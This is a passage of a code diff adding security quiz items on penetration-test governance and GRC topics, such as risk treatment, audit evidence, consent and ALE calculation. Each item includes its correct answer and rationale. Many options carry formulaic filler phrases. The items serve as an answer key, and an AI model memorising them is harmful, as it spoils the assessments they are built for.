+    id: 3699, rank: 3, role: "pentest", topic: "Tiered Testing", difficulty: "EXPERT",
+    q: "Which approach to test frequency is most defensible?",
+    options: ["Never test internal systems because they are not exposed, as a rule","Test critical services more deeply and retest after major change","Test only the systems that are easy to reach and assess, as a rule","Test every system identically each month regardless of its role"],
+    correct: 1, why: "Risk-based. Correct: test critical services more deeply.",
+    hint: "Tier."
+  },
+  {
+    id: 3700, rank: 3, role: "pentest", topic: "Supplier Testing Assurance (Tricky)", difficulty: "EXPERT",
+    q: "A supplier says it 'does penetration testing'. What should you ask?",
+    options: ["Only whether the supplier's report looked long and detailed","Nothing, because the claim alone is enough evidence, as a rule","For scope, dates and how critical findings were fixed","For the tester's personal details and home address"],
+    correct: 2, why: "Assurance needs evidence. Match each option to the facts.",
+    hint: "Evidence."
+  },
+  {
+    id: 3701, rank: 3, role: "pentest", type: "true-false", topic: "Detection Findings", difficulty: "EXPERT",
+    q: "A finding can describe missing detection rather than a technical flaw.",
+    options: ["False","True"],
+    correct: 1, why: "Gaps in monitoring are valid findings. So the statement is true.",
+    hint: "Detection."
+  },
+  {
+    id: 3702, rank: 3, role: "pentest", type: "true-false", topic: "Report Secrecy", difficulty: "EXPERT",
+    q: "Exercise evidence should be shared openly with the whole company.",
+    options: ["False","True"],
+    correct: 0, why: "Control distribution. So the statement is false.",
+    hint: "Protect."
+  },
+  {
+    id: 3703, rank: 3, role: "pentest", type: "true-false", topic: "Timeline Record", difficulty: "EXPERT",
+    q: "Keeping a timeline of actions supports later review.",
+    options: ["False","True"],
+    correct: 1, why: "Records show what happened. So the statement is true.",
+    hint: "Timeline."
+  },
+  {
+    id: 3704, rank: 3, role: "pentest", type: "multiple-select", topic: "Debrief Outputs", difficulty: "EXPERT",
+    q: "Which TWO outputs make an exercise debrief valuable?",
+    options: ["Detection gaps turned into tracked improvement actions, as a rule","A timeline linking attacker activity to defender observations, as a general rule","A pledge not to retest for a year","A list of tools the testers recommend buying, although exceptions can occur","A scorecard ranking analysts by missed events"],
+    correct: [0, 1], why: "Debriefs should drive measurable improvement. Correct includes: a timeline linking attacker activity.",
+    hint: "Actions."
+  },
+  {
+    id: 3705, rank: 3, role: "pentest", type: "multiple-select", topic: "Third Party Impact Planning", difficulty: "EXPERT",
+    q: "Which TWO steps address possible impact on third parties during an exercise?",
+    options: ["Agree in advance how any impact will be handled","Assume third parties are unaffected by definition","Notify them only after the exercise ends, in most environments","Identify partners or providers who could be affected, as a rule","Exclude them from the contract discussion, in most organisations"],
+    correct: [0, 3], why: "Third parties need protection and prior agreement.",
+    hint: "Plan ahead."
+  },
+  {
+    id: 3706, rank: 3, role: "pentest", type: "multiple-select", topic: "Range Versus Production", difficulty: "EXPERT",
+    q: "Which TWO statements compare a test range with production testing?",
+    options: ["Production testing carries no risk of disruption, as a rule","A range allows riskier techniques without production impact","A range cannot be used for detection testing","A range may differ from the real production configuration","A range always matches production exactly, as a general rule"],
+    correct: [1, 3], why: "Each environment has trade-offs.",
+    hint: "Trade-offs."
+  },
+  {
+    id: 3707, rank: 4, role: "pentest", topic: "Independence Conflict", difficulty: "EXPERT",
+    q: "Which arrangement best protects tester independence?",
+    options: ["Using a team that did not build or manage the tested systems, as a rule","Hiding any commercial ties between the parties involved, as a rule","Letting the system owner edit the findings before release","Using the same people to fix and then verify the issues, as a general rule"],
+    correct: 0, why: "Independence supports trust. Match each option to the facts.",
+    hint: "Separate."
+  },
+  {
+    id: 3708, rank: 4, role: "pentest", topic: "Threat-Led Framework Feature", difficulty: "EXPERT",
+    q: "Which feature is typical of threat-led testing for regulated firms?",
+    options: ["Testing carried out with no knowledge of the regulator, in practice","Public disclosure of all results to every customer, under typical conditions","Random testing with no defined scope or objectives, in many situations","Scenarios based on threat intelligence with a control group overseeing"],
+    correct: 3, why: "Structured and governed. Correct: scenarios based on threat intelligence.",
+    hint: "Intelligence."
+  },
+  {
+    id: 3709, rank: 4, role: "pentest", topic: "Bug Bounty Versus Test", difficulty: "EXPERT",
+    q: "Which statement best compares a bug bounty with a penetration test?",
+    options: ["Bounties replace penetration tests completely in every case, under typical conditions","Tests cannot find any issues that bounties would find, as is common in many organisations","They are identical in coverage, cost and method, under typical conditions in practice","They are complementary: bounties give continuous crowd coverage, tests give scoped depth, as a rule"],
+    correct: 3, why: "Complementary. Match each option to the facts.",
+    hint: "Complement."
+  },
+  {
+    id: 3710, rank: 4, role: "pentest", topic: "SLA Design", difficulty: "EXPERT",
+    q: "Which remediation SLA design is most effective?",
+    options: ["Counting the number of findings rather than tracking closure","Silent extensions granted whenever an owner asks for more time, as a rule","Deadlines tied to risk rating with tracked breaches, as a rule","One deadline applied to every finding regardless of its risk"],
+    correct: 2, why: "Risk-based with accountability. Correct: deadlines tied to risk rating.",
+    hint: "Risk-based."
+  },
+  {
+    id: 3711, rank: 4, role: "pentest", topic: "Aggregated Insight", difficulty: "EXPERT",
+    q: "What do findings aggregated across many tests best reveal?",
+    options: ["The cheapest testing vendor across all the engagements, in most cases","Recurring root causes and teams or technologies with repeated weaknesses","The name of the best performing tester of the year, as a general rule","A guaranteed date for the next security incident, although exceptions can occur"],
+    correct: 1, why: "Trend analysis. Correct: recurring root causes.",
+    hint: "Patterns."
+  },
+  {
+    id: 3712, rank: 4, role: "pentest", topic: "Accepted Risk Register", difficulty: "EXPERT",
+    q: "Which practice keeps leadership informed about accepted findings?",
+    options: ["A register with owners and review dates reported to leadership","Accepting risks without naming an owner for them, as a general rule","Removing accepted risks from reports to leadership","Private notes kept by individual testers for themselves"],
+    correct: 0, why: "Transparency. Correct: a register with owners.",
+    hint: "Register."
+  },
+  {
+    id: 3713, rank: 4, role: "pentest", type: "true-false", topic: "Pentest Frequency", difficulty: "EXPERT",
+    q: "A single annual penetration test gives complete assurance for a changing system.",
+    options: ["False","True"],
+    correct: 0, why: "Change introduces new risk. So the statement is false.",
+    hint: "Change."
+  },
+  {
+    id: 3714, rank: 4, role: "pentest", type: "true-false", topic: "Executive Communication", difficulty: "EXPERT",
+    q: "Executives act better on findings linked to business services.",
+    options: ["False","True"],
+    correct: 1, why: "Business context drives decisions. So the statement is true.",
+    hint: "Link."
+  },
+  {
+    id: 3715, rank: 4, role: "pentest", type: "true-false", topic: "Quality Assurance", difficulty: "EXPERT",
+    q: "Reviewing sample reports helps assure a test provider's quality.",
+    options: ["False","True"],
+    correct: 1, why: "Samples show quality. So the statement is true.",
+    hint: "Review."
+  },
+  {
+    id: 3716, rank: 4, role: "pentest", topic: "Incoming Disclosure Report", difficulty: "EXPERT",
+    q: "A researcher reports a flaw in your product through your disclosure channel. What should happen first?",
+    options: ["Wait until the flaw is public before deciding on any action, although exceptions can occur","Acknowledge receipt, triage under the policy and assign an owner for the fix, as a rule","Ask legal to decide whether the researcher can be pursued before any technical review","Reply that only paying customers can submit security reports"],
+    correct: 1, why: "A clear process builds trust and speeds fixes. Correct: acknowledge receipt.",
+    hint: "Process."
+  },
+  {
+    id: 3717, rank: 4, role: "pentest", topic: "Release Gate Criteria", difficulty: "EXPERT",
+    q: "How should security testing relate to release decisions for a high-risk product?",
+    options: ["Only count findings reported by external testers, under typical conditions in practice","Let the release manager decide case by case with no written criteria, although exceptions can occur","Release first and retest after the next incident, under typical conditions in practice","Set criteria in advance so unresolved critical findings block release unless formally accepted"],
+    correct: 3, why: "Gates make decisions consistent and accountable.",
+    hint: "Criteria first."
+  },
+  {
+    id: 3718, rank: 4, role: "pentest", type: "multiple-select", topic: "Provider Rotation Controls", difficulty: "EXPERT",
+    q: "Which TWO controls protect long-term independence of testing providers?",
+    options: ["Use the same provider and team indefinitely, under typical conditions","Let the system owner approve the final wording, as a general rule","Pay providers per finding reported, as is common in many organisations","Separate those who fix findings from those who verify them, as a rule","Rotate or re-tender providers periodically"],
+    correct: [3, 4], why: "Independence needs structural safeguards.",
+    hint: "Structure."
+  },
+  {
+    id: 3719, rank: 4, role: "pentest", type: "multiple-select", topic: "Regulator Evidence Pack", difficulty: "EXPERT",
+    q: "Which TWO items belong in an evidence pack for a regulator reviewing testing?",
+    options: ["Informal chat logs between testers, as a general rule","Evidence that findings were tracked to closure","Raw credentials found during testing, as a general rule","A guarantee that no weaknesses remain","Scope, dates and methodology of the testing, in practice"],
+    correct: [1, 4], why: "Regulators want coverage and follow-through.",
+    hint: "Scope and closure."
+  },
+  {
+    id: 3720, rank: 4, role: "pentest", type: "multiple-select", topic: "Board Findings View", difficulty: "EXPERT",
+    q: "Which TWO views of findings help a board oversee remediation?",
+    options: ["Concentrations of unresolved critical findings by business service","The names of the individual developers involved, as a general rule","A count of pages in each report, as is common in many organisations","A list of every tool used by the testers, in most environments","The trend in repeat findings over time"],
+    correct: [0, 4], why: "Boards need service-level risk and trends. Correct includes: the trend in repeat findings over time.",
+    hint: "Trend."
+  },
+  {
+    id: 3721, rank: 0, role: "grc", topic: "Policy Versus Procedure", difficulty: "BEGINNER",
+    q: "Which description correctly separates a policy from a procedure?",
+    options: ["A policy lists the commands to type, while a procedure sets management intent, as a general rule","They are the same document with two different file names, as is common in many organisations","A policy states what is required and why, while a procedure explains how to do it step by step","A policy is optional, while a procedure is legally binding, although exceptions can occur"],
+    correct: 2, why: "Policies set direction; procedures give steps. Correct: a policy states what is required and why.",
+    hint: "Intent versus steps."
+  },
+  {
+    id: 3722, rank: 0, role: "grc", topic: "Inherent Versus Residual", difficulty: "BEGINNER",
+    q: "Which statement correctly describes residual risk?",
+    options: ["The risk remaining after existing controls have been applied, as a rule","The risk that exists before any controls have been applied, as a rule","The risk of a regulatory fine and nothing else, in most environments","The risk that has been transferred to an insurer, under typical conditions"],
+    correct: 0, why: "Inherent is before controls; residual is after.",
+    hint: "After controls."
+  },
+  {
+    id: 3723, rank: 0, role: "grc", topic: "Data Owner Role (Tricky)", difficulty: "BEGINNER",
+    q: "Who is normally accountable for deciding how a business dataset should be protected?",
+    options: ["The help desk staff who reset passwords for users, in most cases and in normal conditions","The data owner, who is accountable for its classification and access decisions, as a rule","The external auditor reviewing the dataset each year, as is common in many organisations","The server administrator who runs the database each day, as is common in many organisations"],
+    correct: 1, why: "Ownership is accountability; custodians operate.",
+    hint: "Accountable."
+  },
+  {
+    id: 3724, rank: 0, role: "grc", topic: "Audit Evidence Strength", difficulty: "BEGINNER",
+    q: "Which evidence is generally strongest for an auditor testing access removal?",
+    options: ["A manager's email stating that all leavers were removed, in most environments","A verbal assurance from the system administrator, as is common in many organisations","A screenshot with no date or source information, although exceptions can occur","A system-generated report showing account disable dates compared with leaver dates"],
+    correct: 3, why: "System evidence is more reliable.",
+    hint: "System generated."
+  },
+  {
+    id: 3725, rank: 0, role: "grc", topic: "Consent Versus Notice", difficulty: "BEGINNER",
+    q: "A company tells customers how it uses their data in a privacy notice. Does this on its own provide consent?",
+    options: ["No, a notice informs people but consent needs a clear, freely given agreement, as a rule","Yes, because notices replace the need for any legal basis, as a general rule","No, because notices are illegal under data protection law","Yes, because informing people always equals getting consent, as a general rule"],
+    correct: 0, why: "Transparency is not consent. Match each option to the facts.",
+    hint: "Different concepts."
+  },
+  {
+    id: 3726, rank: 0, role: "grc", topic: "Separation Example", difficulty: "BEGINNER",
+    q: "Which arrangement best shows separation of duties?",
+    options: ["Two people share one login to approve payments, as is common in many organisations","The requester approves payments above a set threshold, as is common in many organisations","One person requests a supplier payment and a different person approves it, as a rule","One person requests, approves and pays the supplier invoice, in most environments"],
+    correct: 2, why: "No single person controls the whole process. Correct: one person requests a supplier payment.",
+    hint: "Different people."
+  },
+  {
+    id: 3727, rank: 0, role: "grc", topic: "Exception Treatment", difficulty: "BEGINNER",
+    q: "A team asks to skip a mandatory control for one project. What is the best treatment?",
+    options: ["A permanent exemption that applies to all future projects","A documented, time-limited exception with an owner and approval","An unrecorded verbal agreement between the two managers, as a rule","Removing the control from the policy altogether, in practice"],
+    correct: 1, why: "Exceptions are controlled. Correct: a documented, time-limited exception.",
+    hint: "Document."
+  },
+  {
+    id: 3728, rank: 0, role: "grc", topic: "Awareness Training Type", difficulty: "BEGINNER",
+    q: "Security awareness training is best classified as which type of control?",
+    options: ["An administrative control that influences behaviour","A detective control that logs events for later review","A physical control that limits access to buildings","A technical control that filters network traffic"],
+    correct: 0, why: "Training is an administrative measure.",
+    hint: "People."
+  },
+  {
+    id: 3729, rank: 0, role: "grc", type: "multiple-select", topic: "Privacy Notice Items", difficulty: "BEGINNER",
+    q: "Which TWO items should a privacy notice explain?",
+    options: ["Why personal data is collected","The server rack numbers, as a rule","How long it will be kept, as a rule","The administrator's password, as a rule","Staff holiday dates, in practice"],
+    correct: [0, 2], why: "Transparency. Correct includes: why personal data is collected.",
+    hint: "Purpose."
+  },
+  {
+    id: 3730, rank: 0, role: "grc", type: "true-false", topic: "Compliance Equals Risk Free", difficulty: "BEGINNER",
+    q: "Meeting a compliance standard means an organisation has no security risk.",
+    options: ["False","True"],
+    correct: 0, why: "Standards set baselines. So the statement is false.",
+    hint: "Baseline."
+  },
+  {
+    id: 3731, rank: 0, role: "grc", type: "true-false", topic: "Policy Needs Owner", difficulty: "BEGINNER",
+    q: "A policy should have a named owner responsible for review.",
+    options: ["False","True"],
+    correct: 1, why: "Owners keep policies current. So the statement is true.",
+    hint: "Owner."
+  },
+  {
+    id: 3732, rank: 0, role: "grc", type: "true-false", topic: "Clean Desk Purpose", difficulty: "BEGINNER",
+    q: "A clean desk policy mainly reduces the chance of sensitive papers being seen.",
+    options: ["False","True"],
+    correct: 1, why: "Physical exposure. So the statement is true.",
+    hint: "Papers."
+  },
+  {
+    id: 3733, rank: 0, role: "grc", type: "multiple-select", topic: "Control Type Pairings", difficulty: "BEGINNER",
+    q: "Which TWO pairings of control and type are correct?",
+    options: ["Encryption of data at rest is a physical control, as a rule","A locked server room door is a physical control, in most cases","A mandatory approval step is an administrative control","A written security policy is a technical control","A badge reader is an administrative control, as a rule"],
+    correct: [1, 2], why: "Physical, technical and administrative controls differ.",
+    hint: "Types."
+  },
+  {
+    id: 3734, rank: 0, role: "grc", type: "multiple-select", topic: "Lawful Processing Basics", difficulty: "BEGINNER",
+    q: "Which TWO statements about personal data processing are correct?",
+    options: ["An individual can ask what personal data is held about them","An organisation needs a lawful basis to process personal data","Individuals can demand any internal company document, as a rule","Data may be reused for any purpose once collected, in practice","Consent is the only possible lawful basis, in many situations"],
+    correct: [0, 1], why: "Rights and lawful bases are core ideas. Correct includes: an organisation needs a lawful basis.",
+    hint: "Lawful basis."
+  },
+  {
+    id: 3735, rank: 1, role: "grc", topic: "Risk Treatment Selection", difficulty: "INTERMEDIATE",
+    q: "A company stops offering an online service because the risk is too high. Which risk response is this?",
+    options: ["Transfer, because an insurer now carries some of the loss, as a rule","Acceptance, because the remaining risk was tolerated, in practice","Mitigation, because extra controls were added to the service","Avoidance, because the activity creating the risk has been removed"],
+    correct: 3, why: "Avoid, mitigate, transfer, accept.",
+    hint: "Stop doing it."
+  },
+  {
+    id: 3736, rank: 1, role: "grc", topic: "SOC 2 Report Types", difficulty: "INTERMEDIATE",
+    q: "Which statement correctly contrasts a SOC 2 Type 1 and Type 2 report?",
+    options: ["Type 1 tests effectiveness over a year, while Type 2 is only a questionnaire, as is common in many organisations","Type 2 covers only financial reporting controls, under typical conditions in practice","Type 2 tests operating effectiveness over a period, while Type 1 describes design at a point in time, as a rule","They are identical in coverage and in the level of assurance, under typical conditions in practice"],
+    correct: 2, why: "Period testing gives stronger assurance. Correct: type 2 tests operating effectiveness over a period.",
+    hint: "Period."
+  },
+  {
+    id: 3737, rank: 1, role: "grc", topic: "Controller Processor", difficulty: "INTERMEDIATE",
+    q: "A cloud provider stores customer data and processes it only on the customer's instructions. What is the provider's role?",
+    options: ["A supervisory authority supervising the controller, as a general rule","The controller, because it physically holds the data, as a general rule","A data subject whose information is being stored","A processor acting on the controller's documented instructions, as a rule"],
+    correct: 3, why: "Processors act on instructions.",
+    hint: "Instructions."
+  },
+  {
+    id: 3738, rank: 1, role: "grc", topic: "Sampling Rationale", difficulty: "INTERMEDIATE",
+    q: "An auditor tests 25 of 500 transactions. What is the main caveat when reporting the result?",
+    options: ["The conclusion applies to the population only with a reasonable sampling basis and has uncertainty, as a rule","The result proves that all 500 transactions are correct, under typical conditions in practice","The sample is irrelevant to the population that was tested","Sampling is not allowed in any audit or review, under typical conditions in practice"],
+    correct: 0, why: "Samples support reasonable, not absolute, assurance.",
+    hint: "Uncertainty."
+  },
+  {
+    id: 3739, rank: 1, role: "grc", topic: "Control Test Gap", difficulty: "INTERMEDIATE",
+    q: "A control owner states a control works, but no testing has been done. How should the control be treated?",
+    options: ["As removed from the scope of the review, as a general rule","As effective, because the owner said that it works","As unproven until testing evidence supports its operation","As ineffective, regardless of any evidence offered later"],
+    correct: 2, why: "Assertion is not evidence. Match each option to the facts.",
+    hint: "Prove it."
+  },
+  {
+    id: 3740, rank: 1, role: "grc", topic: "Supplier Tier Logic", difficulty: "INTERMEDIATE",
+    q: "Which supplier should get the deepest due diligence?",
+    options: ["A landscaping contractor working in the car park","A payroll provider holding all employee personal data and bank details","A coffee machine vendor visiting the office once a month","A stationery supplier with no access to company data, as a general rule"],
+    correct: 1, why: "Depth follows data and criticality.",
+    hint: "Data."
+  },
+  {
+    id: 3741, rank: 1, role: "grc", topic: "Training Report Reading", difficulty: "INTERMEDIATE",
+    exhibit: "Group Assigned Completed\nStaff 400 372\nManagers 60 59\nContractors 80 41\nTarget: 95%",
+    q: "Using this table, which conclusion is best supported?",
+    options: ["All groups meet the target completion figure, as a general rule","Contractor completion is well below target and needs follow-up","Managers have the lowest completion rate of the groups","Contractors exceed the target completion figure, as a rule"],
+    correct: 1, why: "Read the numbers. Correct: contractor completion is well below target.",
+    hint: "Compare."
+  },
+  {
+    id: 3742, rank: 1, role: "grc", topic: "DPIA Trigger (Tricky)", difficulty: "INTERMEDIATE",
+    q: "Which situation most clearly triggers a data protection impact assessment?",
+    options: ["Replacing the office chairs on the third floor, in many situations","Updating the company logo on the website, under typical conditions","Changing the lunch menu in the staff canteen, in most environments","Large-scale processing of sensitive health data with new technology"],
+    correct: 3, why: "High-risk processing needs an assessment. Correct: large-scale processing of sensitive health data.",
+    hint: "High risk."
+  },
+  {
+    id: 3743, rank: 1, role: "grc", type: "multiple-select", topic: "Strong Audit Evidence", difficulty: "INTERMEDIATE",
+    q: "Which TWO sources are more reliable audit evidence?",
+    options: ["Verbal statements only, although exceptions can occur","Documents edited by the auditee, as a general rule","Evidence obtained directly by the auditor, as a rule","Undated screenshots, although exceptions can occur","System-generated reports"],
+    correct: [2, 4], why: "Independent evidence is stronger. Correct includes: system-generated reports.",
+    hint: "Independent."
+  },
+  {
+    id: 3744, rank: 1, role: "grc", type: "true-false", topic: "Sampling Certainty", difficulty: "INTERMEDIATE",
+    q: "A clean audit sample guarantees that every item in the population is correct.",
+    options: ["False","True"],
+    correct: 0, why: "Samples give reasonable assurance. So the statement is false.",
+    hint: "Reasonable."
+  },
+  {
+    id: 3745, rank: 1, role: "grc", type: "true-false", topic: "Avoid Versus Transfer", difficulty: "INTERMEDIATE",
+    q: "Insurance is a form of risk transfer.",
+    options: ["False","True"],
+    correct: 1, why: "It moves part of financial impact. So the statement is true.",
+    hint: "Transfer."
+  },
+  {
+    id: 3746, rank: 1, role: "grc", type: "true-false", topic: "Notice Equals Consent", difficulty: "INTERMEDIATE",
+    q: "A privacy notice automatically provides valid consent.",
+    options: ["False","True"],
+    correct: 0, why: "Consent is distinct. So the statement is false.",
+    hint: "Different."
+  },
+  {
+    id: 3747, rank: 1, role: "grc", type: "multiple-select", topic: "Evidence Reliability Factors", difficulty: "INTERMEDIATE",
+    q: "Which TWO factors make audit evidence more reliable?",
+    options: ["It is verbal and undated, as is common in many organisations","It was edited for clarity before review, in most cases","It comes from independent sources, as a rule","It is generated by systems rather than by people, as a rule","It was supplied by the control owner alone, in practice"],
+    correct: [2, 3], why: "Independence and system generation improve reliability.",
+    hint: "Independent."
+  },
+  {
+    id: 3748, rank: 1, role: "grc", type: "multiple-select", topic: "Assurance Document Facts", difficulty: "INTERMEDIATE",
+    q: "Which TWO statements about third-party assurance documents are correct?",
+    options: ["A certificate guarantees that no breach will occur, under typical conditions","A SOC 2 report describes controls at a service organisation","An ISO 27001 certificate has a stated scope that should be checked, as a rule","Scope statements are irrelevant to reliance, as is common in many organisations","A SOC 2 report covers every control the customer runs, in most organisations"],
+    correct: [1, 2], why: "Assurance reports have scope and limits.",
+    hint: "Scope."
+  },
+  {
+    id: 3749, rank: 2, role: "grc", topic: "ALE Calculation", difficulty: "ADVANCED",
+    q: "An asset worth 200,000 has an exposure factor of 25% and an annual rate of occurrence of 0.4. What is the ALE?",
+    options: ["10,000, because ALE equals SLE divided by ARO, under typical conditions","80,000, because ALE equals asset value multiplied by ARO, as a general rule","20,000, because SLE is 50,000 and ALE is SLE multiplied by ARO, as a rule","50,000, because ALE simply equals the single loss expectancy, as a rule"],
+    correct: 2, why: "SLE = 200,000 x 0.25 = 50,000; ALE = 50,000 x 0.4.",
+    hint: "Multiply."
+  },
+  {
+    id: 3750, rank: 2, role: "grc", topic: "Expired Exception", difficulty: "ADVANCED",
+    exhibit: "ID Exception Owner Expires\n11 Legacy TLS on payment API - 2025-02-01\n12 Old VPN client J.Smith 2027-06-01",
+    q: "Which finding in this register needs action first?",
+    options: ["Exception 11, which expired and has no owner, as a general rule","Neither, because exceptions never expire once approved","Exception 12, because it has an owner assigned, as a rule","Exception 12, which has an owner and a future review date"],
+    correct: 0, why: "Expired and unowned means hidden risk. Correct: exception 11, which expired and has no owner.",
+    hint: "Expired."
+  },
+  {
+    id: 3751, rank: 2, role: "grc", topic: "Cross Border Transfer", difficulty: "ADVANCED",
+    q: "A firm wants to move personal data to a country without an adequacy decision. What is typically needed?",
+    options: ["Approval from the sales director of the company, as is common in many organisations","Nothing, as personal data can move anywhere without checks, under typical conditions","A lawful transfer mechanism such as standard contractual clauses plus an assessment, as a rule","A verbal agreement with the recipient in the other country, in most environments"],
+    correct: 2, why: "Transfers need safeguards. Match each option to the facts.",
+    hint: "Mechanism."
+  },
+  {
+    id: 3752, rank: 2, role: "grc", topic: "Evidence Period", difficulty: "ADVANCED",
+    q: "An auditor needs to show a control operated all year. Which evidence is best?",
+    options: ["Dated records sampled across the full period","A policy document written earlier this month, as a rule","A single screenshot taken from the system last week","A verbal confirmation from the control owner, as a rule"],
+    correct: 0, why: "Evidence must cover the period. Correct: dated records sampled across the full period.",
+    hint: "Period."
+  },
+  {
+    id: 3753, rank: 2, role: "grc", topic: "Appetite Statement Quality", difficulty: "ADVANCED",
+    q: "Which risk appetite statement is most useful for decisions?",
+    options: ["A statement that never changes however the business changes","Clear limits that decision makers can apply, approved by leaders, as a rule","A vague statement such as 'we accept low risk'","A statement known only to the risk team, under typical conditions"],
+    correct: 1, why: "Appetite must be actionable. Correct: clear limits that decision makers can apply.",
+    hint: "Clear limits."
+  },
+  {
+    id: 3754, rank: 2, role: "grc", topic: "Questionnaire Reliance", difficulty: "ADVANCED",
+    q: "A supplier completes a self-assessment questionnaire with all 'yes' answers. What is the best next step?",
+    options: ["Accept it and file it, since every answer was yes, as a rule","Reject it because self-assessments are worthless, as a rule","Ask the supplier to repeat the questionnaire three times","Seek evidence for key answers in proportion to the risk, as a rule"],
+    correct: 3, why: "Self-assessment needs validation for critical suppliers.",
+    hint: "Verify."
+  },
+  {
+    id: 3755, rank: 2, role: "grc", topic: "Findings Severity", difficulty: "ADVANCED",
+    q: "Which audit finding should be rated most severe?",
+    options: ["A missing page number in an appendix, under typical conditions in practice","A late meeting invitation sent to the auditors, in most environments","A typographical error in the title of a policy, in most environments","A key control failed and the failure was not fixed after the agreed date"],
+    correct: 3, why: "Severity follows impact and repetition. Correct: a key control failed.",
+    hint: "Impact."
+  },
+  {
+    id: 3756, rank: 2, role: "grc", topic: "Incident Notification Clock", difficulty: "ADVANCED",
+    q: "A personal data breach is confirmed. A 72-hour regulatory notification rule applies. When does the clock typically start?",
+    options: ["From when the investigation has finished and the report is written","From when the organisation becomes aware of the breach","From when the media first reports the breach, in most environments","From the end of the organisation's financial year"],
+    correct: 1, why: "Awareness starts the clock. Match each option to the facts.",
+    hint: "Aware."
+  },
+  {
+    id: 3757, rank: 2, role: "grc", type: "true-false", topic: "Exception Expiry", difficulty: "ADVANCED",
+    q: "An exception should have an expiry or review date.",
+    options: ["False","True"],
+    correct: 1, why: "Exceptions are temporary. So the statement is true.",
+    hint: "Expire."
+  },
+  {
+    id: 3758, rank: 2, role: "grc", type: "true-false", topic: "Self Assessment Proof", difficulty: "ADVANCED",
+    q: "A completed self-assessment questionnaire is proof of control operation.",
+    options: ["False","True"],
+    correct: 0, why: "It is a claim. So the statement is false.",
+    hint: "Claim."
+  },
+  {
+    id: 3759, rank: 2, role: "grc", type: "true-false", topic: "Aggregate Risk", difficulty: "ADVANCED",
+    q: "Aggregating related risks can reveal exposure larger than any single entry.",
+    options: ["False","True"],
+    correct: 1, why: "Combined exposure. So the statement is true.",
+    hint: "Combine."
+  },
+  {
+    id: 3760, rank: 2, role: "grc", type: "multiple-select", topic: "Quantification Caveats", difficulty: "ADVANCED",
+    q: "Which TWO cautions apply to quantitative risk estimates?",
+    options: ["Ranges can be more honest than single figures, as a rule","Assumptions need not be recorded, as a general rule","Estimates rely on assumptions that should be stated","Precise figures prove the estimate is accurate, as a rule","Past incidents make future losses certain, in practice"],
+    correct: [0, 2], why: "Be open about uncertainty. Correct: ranges can be more honest than single figures.",
+    hint: "Assumptions."
+  },
+  {
+    id: 3761, rank: 2, role: "grc", type: "multiple-select", topic: "Issue Management Practices", difficulty: "ADVANCED",
+    q: "Which TWO practices improve issue management?",
+    options: ["Issues are closed when the deadline passes","Each issue has an owner and a due date","Several owners share each issue equally","Overdue issues escalate according to severity","Severity is set by the issue owner alone"],
+    correct: [1, 3], why: "Ownership and escalation drive closure. Correct includes: each issue has an owner and a due date.",
+    hint: "Owner."
+  },
+  {
+    id: 3762, rank: 2, role: "grc", type: "multiple-select", topic: "Exception Review Triggers", difficulty: "ADVANCED",
+    q: "Which TWO events should trigger a review of a policy exception?",
+    options: ["The exception reaches its expiry date, as a rule","The exception was granted on a Monday, although exceptions can occur","The exception form is a different colour, in many situations","The business condition that justified it has changed, as a rule","A new employee joins the team, although exceptions can occur"],
+    correct: [0, 3], why: "Exceptions depend on conditions and time limits.",
+    hint: "Change and expiry."
+  },
+  {
+    id: 3763, rank: 3, role: "grc", topic: "Three Lines Model (Tricky)", difficulty: "EXPERT",
+    q: "In the three lines model, which role best describes internal audit?",
+    options: ["Independent assurance to the board on the effectiveness of governance and risk management, as a rule","Setting the organisation's risk appetite for the board","Writing every policy that applies across the company, under typical conditions in practice","Owning and operating controls day to day in the business, under typical conditions in practice"],
+    correct: 0, why: "Third line is independent. Correct: independent assurance.",
+    hint: "Independent."
+  },
+  {
+    id: 3764, rank: 3, role: "grc", topic: "Concentration Table", difficulty: "EXPERT",
+    exhibit: "Critical services: 12\nHosted by Supplier A: 10\nExit plan documented: 1 of 12\nTested failover: 0",
+    q: "Which observation in this table best indicates a concentration risk?",
+    options: ["One exit plan is documented for the services, under typical conditions in practice","The supplier is a well-known and respected provider","Ten of twelve critical services depend on one supplier with an untested exit plan, as a rule","Twelve critical services exist in total"],
+    correct: 2, why: "Dependence plus untested exit.",
+    hint: "Dependence."
+  },
+  {
+    id: 3765, rank: 3, role: "grc", topic: "Control Mapping Benefit", difficulty: "EXPERT",
+    q: "What is the main benefit of mapping one control library to several frameworks?",
+    options: ["It eliminates all risk to the organisation, as is common in many organisations","It reduces duplicate testing while providing evidence for multiple requirements","It removes the need for control owners across the business, as a general rule","It guarantees compliance with every framework mapped, in most environments"],
+    correct: 1, why: "Reuse of evidence. Correct: it reduces duplicate testing.",
+    hint: "Reuse."
+  },
+  {
+    id: 3766, rank: 3, role: "grc", topic: "KRI Versus KPI", difficulty: "EXPERT",
+    q: "Which statement best distinguishes a KRI from a KPI?",
+    options: ["A KRI signals changing risk exposure, while a KPI measures performance against objectives","A KRI measures staff happiness, while a KPI measures risk, as is common in many organisations","They are identical measures with different names","A KRI is only ever used by the auditors, under typical conditions in practice"],
+    correct: 0, why: "Different purposes. Correct: a KRI signals changing risk exposure.",
+    hint: "Risk signal."
+  },
+  {
+    id: 3767, rank: 3, role: "grc", topic: "Tolerance Breach Action", difficulty: "EXPERT",
+    q: "A metric moves outside risk tolerance. What is the best action?",
+    options: ["Wait until the annual review to look at the breach, under typical conditions","Remove the metric from the dashboard altogether, as is common in many organisations","Escalate to the accountable owner for a timely decision on response, as a rule","Quietly raise the tolerance so the metric is back inside, as a general rule"],
+    correct: 2, why: "Breach needs a decision. Match each option to the facts.",
+    hint: "Escalate."
+  },
+  {
+    id: 3768, rank: 3, role: "grc", topic: "Regulatory Overlap (Tricky)", difficulty: "EXPERT",
+    q: "Two regulations ask for similar controls. What is the best approach?",
+    options: ["Ignore the overlap and hope the auditors notice nothing, as a rule","Test each regulation separately and test the same control twice","Delete the evidence for one of the regulations","Map requirements to shared controls and agree single ownership"],
+    correct: 3, why: "Reduce duplication. Correct: map requirements to shared controls.",
+    hint: "Map."
+  },
+  {
+    id: 3769, rank: 3, role: "grc", topic: "Audit Committee Information", difficulty: "EXPERT",
+    q: "Which information best helps an audit committee oversee cyber risk?",
+    options: ["Raw packet captures from the network sensors","Trends in key risk indicators and the status of overdue high-risk issues","Every alert the tools generated during the quarter, as a general rule","Exploit details for each weakness found, as is common in many organisations"],
+    correct: 1, why: "Governance information. Correct: trends in key risk indicators.",
+    hint: "Trend."
+  },
+  {
+    id: 3770, rank: 3, role: "grc", type: "multiple-select", topic: "Control Debt Signals", difficulty: "EXPERT",
+    q: "Which TWO measures indicate growing control debt?",
